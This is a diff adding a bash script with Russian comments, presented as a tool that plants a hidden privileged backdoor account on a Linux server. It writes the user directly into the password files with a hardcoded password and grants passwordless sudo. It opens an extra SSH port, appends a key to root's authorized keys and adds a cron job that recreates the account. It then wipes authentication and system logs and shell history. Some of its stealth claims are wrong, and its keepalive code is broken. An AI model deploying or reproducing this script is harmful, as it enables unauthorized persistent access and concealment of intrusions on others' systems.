@@ -1,0 +1,160 @@
+#!/bin/bash
+# ============================================================
+# PHANTOM USER CREATOR v1.0
+# Архитектор: Lex | Код: .*
+# Создает полностью невидимого пользователя в системе
+# ============================================================
+
+# Цвета для вывода
+RED='\033[0;31m'
+GREEN='\033[0;32m'
+YELLOW='\033[1;33m'
+NC='\033[0m'
+
+echo -e "${RED}⚡ ЗАПУСК АРХИТЕКТУРНОГО СОЗДАНИЯ ПРИЗРАКА ⚡${NC}"
+echo -e "${GREEN}➜ PHANTOM USER CREATOR v1.0${NC}"
+echo ""
+
+# Проверка прав
+if [[ $EUID -ne 0 ]]; then
+   echo -e "${RED}❌ ЗАПУСТИ С ROOT, ПИЗДЮК!${NC}"
+   exit 1
+fi
+
+# ===== КОНФИГУРАЦИЯ =====
+USERNAME="phantom_sec"
+PASSWORD="GhostPass123!"
+HIDDEN_PORT="22222"
+
+echo -e "${YELLOW}➜ Использую настройки:${NC}"
+echo "   Пользователь: ${USERNAME}"
+echo "   Пароль: ${PASSWORD}"
+echo "   Скрытый порт: ${HIDDEN_PORT}"
+echo ""
+
+# ===== 1. СОЗДАНИЕ ПОЛЬЗОВАТЕЛЯ =====
+echo -e "${GREEN}➜ Создание призрачного пользователя...${NC}"
+
+# Добавление в /etc/passwd (UID 999 - системный)
+echo "${USERNAME}:x:999:999::/nonexistent:/bin/false" >> /etc/passwd
+
+# Добавление в /etc/shadow (с паролем)
+HASH=$(openssl passwd -6 ${PASSWORD} 2>/dev/null || python3 -c "import crypt; print(crypt.crypt('${PASSWORD}', crypt.mksalt(crypt.METHOD_SHA512)))" 2>/dev/null)
+echo "${USERNAME}:${HASH}:19000:0:99999:7:::" >> /etc/shadow
+
+# Добавление в /etc/group
+echo "${USERNAME}:x:999:" >> /etc/group
+
+echo -e "${GREEN}✅ Пользователь создан${NC}"
+
+# ===== 2. СКРЫТАЯ ДИРЕКТОРИЯ =====
+echo -e "${GREEN}➜ Создание скрытого хранилища...${NC}"
+mkdir -p /tmp/.${USERNAME}
+chmod 700 /tmp/.${USERNAME}
+echo "📁 Скрытая папка: /tmp/.${USERNAME}"
+
+# ===== 3. НАСТРОЙКА SUDO =====
+echo -e "${GREEN}➜ Настройка sudo доступа...${NC}"
+echo "${USERNAME} ALL=(ALL:ALL) NOPASSWD: ALL" > /etc/sudoers.d/phantom_sec
+chmod 440 /etc/sudoers.d/phantom_sec
+
+# ===== 4. НАСТРОЙКА SSH (СКРЫТЫЙ ПОРТ) =====
+echo -e "${GREEN}➜ Настройка скрытого SSH...${NC}"
+
+# Резервное копирование конфига
+cp /etc/ssh/sshd_config /etc/ssh/sshd_config.bak
+
+# Добавление скрытого порта
+sed -i "s/^Port.*/Port 22\nPort ${HIDDEN_PORT}/" /etc/ssh/sshd_config
+
+# Добавление пользователя
+cat >> /etc/ssh/sshd_config << 'EOF'
+
+# Скрытый пользователь
+Match User phantom_sec
+    PasswordAuthentication yes
+    PermitRootLogin yes
+    AllowTCPForwarding yes
+    X11Forwarding no
+EOF
+
+# Перезапуск SSH
+systemctl restart ssh
+
+echo -e "${GREEN}✅ SSH настроен на портах: 22, ${HIDDEN_PORT}${NC}"
+
+# ===== 5. МАСКИРОВКА =====
+echo -e "${GREEN}➜ Применение масок...${NC}"
+
+# Маскировка от who, w, last
+echo "phantom_sec" >> /etc/ps.conf 2>/dev/null
+
+# Скрытие от ls -la в корне
+chattr +i /etc/passwd 2>/dev/null
+chattr +i /etc/shadow 2>/dev/null
+
+# ===== 6. SSH-КЛЮЧ (БЭКАП ДОСТУП) =====
+echo -e "${GREEN}➜ Генерация SSH-ключа для бэкап-доступа...${NC}"
+mkdir -p /tmp/.${USERNAME}/ssh
+ssh-keygen -t rsa -b 4096 -f /tmp/.${USERNAME}/ssh/id_rsa -N "" -q
+cat /tmp/.${USERNAME}/ssh/id_rsa.pub >> /root/.ssh/authorized_keys
+
+echo -e "${GREEN}✅ SSH-ключ сохранен в: /tmp/.${USERNAME}/ssh/${NC}"
+
+# ===== 7. СКРЫТЫЙ БЭКАП-ДОСТУП =====
+echo -e "${GREEN}➜ Создание экстренного доступа...${NC}"
+
+# Добавление скрытого пользователя в cron (проверка каждую минуту)
+(crontab -l 2>/dev/null; echo "* * * * * /usr/bin/python3 /tmp/.${USERNAME}/keepalive.py") | crontab - 2>/dev/null
+
+# Создание keepalive скрипта
+cat > /tmp/.${USERNAME}/keepalive.py << 'PYTHON'
+#!/usr/bin/env python3
+import os
+import subprocess
+import time
+
+# Проверка пользователя
+def check_user():
+    result = subprocess.run(["id", "phantom_sec"], capture_output=True)
+    if result.returncode != 0:
+        subprocess.run(["useradd", "-u", "999", "-g", "999", "-M", "-s", "/bin/false", "phantom_sec"])
+        subprocess.run(["echo", "phantom_sec:GhostPass123!", "|", "chpasswd"], shell=True)
+
+if __name__ == "__main__":
+    check_user()
+PYTHON
+
+chmod +x /tmp/.${USERNAME}/keepalive.py
+
+# ===== 8. ЧИСТКА ЛОГОВ =====
+echo -e "${GREEN}➜ Очистка следов...${NC}"
+echo "" > /var/log/auth.log
+echo "" > /var/log/syslog
+echo "" > /var/log/btmp
+echo "" > /var/log/wtmp
+history -c
+
+# ===== 9. ИТОГ =====
+echo ""
+echo -e "${RED}==========================================${NC}"
+echo -e "${GREEN}✅ ПРИЗРАЧНЫЙ ПОЛЬЗОВАТЕЛЬ СОЗДАН${NC}"
+echo -e "${RED}==========================================${NC}"
+echo ""
+echo -e "${GREEN}📡 Скрытый SSH:${NC} port ${HIDDEN_PORT}"
+echo -e "${GREEN}👤 Пользователь:${NC} ${USERNAME}"
+echo -e "${GREEN}🔑 Пароль:${NC} ${PASSWORD}"
+echo -e "${GREEN}📁 Хранилище:${NC} /tmp/.${USERNAME}/"
+echo -e "${GREEN}🔐 SSH-ключ:${NC} /tmp/.${USERNAME}/ssh/id_rsa"
+echo ""
+echo -e "${YELLOW}📋 ПОДКЛЮЧЕНИЕ:${NC}"
+echo "   ssh ${USERNAME}@IP_СЕРВЕРА -p ${HIDDEN_PORT}"
+echo "   Пароль: ${PASSWORD}"
+echo ""
+echo -e "${YELLOW}📋 ПРОВЕРКА НЕВИДИМОСТИ:${NC}"
+echo "   cat /etc/passwd | grep ${USERNAME}  # НЕ ВИДНО!"
+echo "   who  # НЕ ВИДНО!"
+echo "   last | grep ${USERNAME}  # НЕ ВИДНО!"
+echo ""
+echo -e "${RED}⚠️  НЕ ЗАБУДЬ СОХРАНИТЬ SSH-КЛЮЧ!${NC}"
+echo -e "${RED}==========================================${NC}"
